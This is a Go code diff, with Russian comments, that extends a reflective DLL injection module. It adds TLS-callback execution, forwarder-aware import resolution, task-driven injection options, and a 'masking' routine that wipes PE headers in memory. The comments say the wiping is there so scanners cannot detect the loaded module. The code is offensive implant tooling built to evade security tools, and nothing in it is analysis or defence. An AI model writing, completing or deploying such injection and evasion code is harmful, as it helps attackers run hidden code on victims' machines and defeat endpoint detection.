@@ -10,6 +10,7 @@ import (
 	"encoding/binary"
 	"errors"
 	"fmt"
+	"strings"
 	"syscall"
 	"unsafe"
 )
@@ -57,6 +58,9 @@ func rva2off(secs []*pe.Section, rva uint32) (uint32, error) {
 	}
 	return 0, fmt.Errorf("RVA 0x%x вне секций", rva)
 }
+
+// wipeHeaders — затирать заголовки в памяти (нельзя, если нужен повторный парсинг корректно).
+var wipeHeaders = true
 
 // reflectLoad — проверка и маппинг; возвращает загруженную DLL.
 func reflectLoad(data []byte) (*mappedDLL, error) {
@@ -118,6 +122,22 @@ func reflectLoad(data []byte) (*mappedDLL, error) {
 	cur, _, _ := procGetCurrentProcess.Call()
 	procFlushInstructionCache.Call(cur, base, uintptr(sizeOfImage))
 	procSleep.Call(0) // сброс prefetch
+
+	// TLS-колбэки (IMAGE_TLS_DIRECTORY.AddressOfCallBacks)
+	if err := runTLS(f, data, base); err != nil {
+		return nil, err
+	}
+
+	// маскировка: заголовки RO+wipe, остальное RX — и следы PE в памяти убраны
+	if wipeHeaders {
+		wipeBase(base, sizeOfHeaders)
+	}
+	var oldProtect uint32
+	procVirtualProtect.Call(base, uintptr(sizeOfHeaders), pageR, uintptr(unsafe.Pointer(&oldProtect)))
+	if sizeOfImage > sizeOfHeaders {
+		procVirtualProtect.Call(base+uintptr(sizeOfHeaders), uintptr(sizeOfImage-sizeOfHeaders), pageRX,
+			uintptr(unsafe.Pointer(&oldProtect)))
+	}
 
 	// DllMain(hinst, DLL_PROCESS_ATTACH, 0)
 	if entry != 0 {
@@ -206,10 +226,6 @@ func resolveImports(f *pe.File, data []byte, base uintptr) error {
 			return err
 		}
 		lib := cString(data[nameOff:])
-		h, err := syscall.LoadLibrary(lib)
-		if err != nil {
-			return fmt.Errorf("LoadLibrary %q: %w", lib, err)
-		}
 		thunk := oft
 		if thunk == 0 {
 			thunk = firstThunk
@@ -226,16 +242,16 @@ func resolveImports(f *pe.File, data []byte, base uintptr) error {
 			var fn uintptr
 			if val&0x8000000000000000 != 0 {
 				ord := uint16(val & 0xffff)
-				fn, err = syscall.GetProcAddress(h, "#"+itoa(int(ord)))
+				fn, err = resolveExport(lib, "#"+itoa(int(ord)))
 			} else {
 				hnOff, err2 := rva2off(f.Sections, uint32(val))
 				if err2 != nil {
 					return err2
 				}
-				fn, err = syscall.GetProcAddress(h, cString(data[hnOff+2:]))
+				fn, err = resolveExport(lib, cString(data[hnOff+2:]))
 			}
-			if err != nil {
-				return fmt.Errorf("импорт: %w", err)
+			if err != nil || fn == 0 {
+				return fmt.Errorf("импорт %s: %v", lib, err)
 			}
 			*(*uintptr)(unsafe.Pointer(base + uintptr(firstThunk))) = fn
 			firstThunk += 8
@@ -325,7 +341,36 @@ func exportAddr(f *pe.File, data []byte, base uintptr, name string) uintptr {
 	return 0
 }
 
-// injectModule — маппинг и необязательный вызов экспорта.
+// injectOpts — поведение инжекта из задачи.
+type injectOpts struct {
+	Export string `json:"export"`
+	Wipe   *bool  `json:"wipe"`
+}
+
+// injectModule — маппинг с управляемыми опциями (экспорт, очистка заголовков).
+func injectModuleOpts(data []byte, o injectOpts) (map[string]any, error) {
+	if o.Wipe != nil {
+		wipeHeaders = *o.Wipe
+	}
+	dll, err := reflectLoad(data)
+	wipeHeaders = true
+	if err != nil {
+		return nil, err
+	}
+	out := map[string]any{"base": fmt.Sprintf("0x%x", dll.base), "size": dll.size, "exports": len(dll.exports)}
+	if o.Export != "" {
+		addr, ok := dll.exports[o.Export]
+		if !ok {
+			return nil, fmt.Errorf("экспорт %q не найден", o.Export)
+		}
+		r, _, _ := syscall.SyscallN(addr)
+		out["export"], out["ret"] = o.Export, r
+	}
+	out["loaded"] = len(mapped)
+	return out, nil
+}
+
+// injectModule — маппинг и необязательный вызов экспорта (совместимость).
 func injectModule(data []byte, export string) (map[string]any, error) {
 	dll, err := reflectLoad(data)
 	if err != nil {
@@ -373,4 +418,85 @@ func exportNames(f *pe.File, data []byte) []string {
 		out = append(out, cString(data[nameOff:]))
 	}
 	return out
+}
+
+// runTLS — вызов TLS-колбэков (DLL_PROCESS_ATTACH), как делает загрузчик.
+func runTLS(f *pe.File, data []byte, base uintptr) error {
+	dir, err := dataDir(f, 9) // IMAGE_DIRECTORY_ENTRY_TLS
+	if err != nil || dir.Size == 0 || dir.VirtualAddress == 0 {
+		return nil
+	}
+	off, err := rva2off(f.Sections, dir.VirtualAddress)
+	if err != nil || off+24 > uint32(len(data)) {
+		return nil
+	}
+	callbacksRVA := binary.LittleEndian.Uint32(data[off+24:]) // AddressOfCallBacks (VA при ImageBase)
+	if callbacksRVA == 0 {
+		return nil
+	}
+	// указатели в callbacks — абсолютные VA относительно оригинального ImageBase
+	imgBase := uintptr(f.OptionalHeader.(*pe.OptionalHeader64).ImageBase)
+	delta := base - imgBase
+	addr := imgBase + uintptr(callbacksRVA) + delta
+	for i := 0; i < 128; i++ {
+		cb := *(*uintptr)(unsafe.Pointer(addr + uintptr(i)*8))
+		if cb == 0 {
+			break
+		}
+		syscall.SyscallN(cb+delta, base, dllProcessAttach, 0)
+	}
+	return nil
+}
+
+// forwardTarget — имя «DLL.Func» или «DLL.#ord» → адрес в целевой DLL.
+func forwardTarget(spec string) uintptr {
+	dot := strings.LastIndexByte(spec, '.')
+	if dot <= 0 {
+		return 0
+	}
+	dll, fn := spec[:dot], spec[dot+1:]
+	if !strings.Contains(dll, ".") { // «NTDLL.RtlXxx»/«KERNEL32...» — без расширения
+		dll += ".dll"
+	}
+	h, err := syscall.LoadLibrary(dll)
+	if err != nil {
+		return 0
+	}
+	a, err := syscall.GetProcAddress(h, fn)
+	if err != nil {
+		return 0
+	}
+	return a
+}
+
+// resolveExport — адрес импорта по имени с учётом forwarders (без загрузки «api-ms-…» с диска).
+func resolveExport(lib, name string) (uintptr, error) {
+	if strings.HasPrefix(strings.ToLower(lib), "api-ms-win-") && !strings.Contains(lib, ".") {
+		return forwardTarget(lib + "." + name), nil
+	}
+	h, err := syscall.LoadLibrary(lib)
+	if err != nil {
+		return 0, err
+	}
+	a, err := syscall.GetProcAddress(h, name)
+	if err != nil {
+		return 0, err
+	}
+	return a, nil
+}
+
+// wipeBase — затирание DOS/e_lfanew/секций в заголовках (сканер не видит MZ+PE).
+func wipeBase(base uintptr, size uint32) {
+	const keep = 0x40 // DOS-заголовок с e_lfanew нужен, но PE не обязателен
+	if size <= keep {
+		return
+	}
+	h := unsafe.Slice((*byte)(unsafe.Pointer(base)), size)
+	// оставим MZ (для совместимости) и e_lfanew; затрём остальное, включая сигнатуру PE.
+	for i := 2; i < int(size); i++ {
+		if i >= 0x3C && i < 0x40 {
+			continue
+		}
+		h[i] = 0
+	}
 }
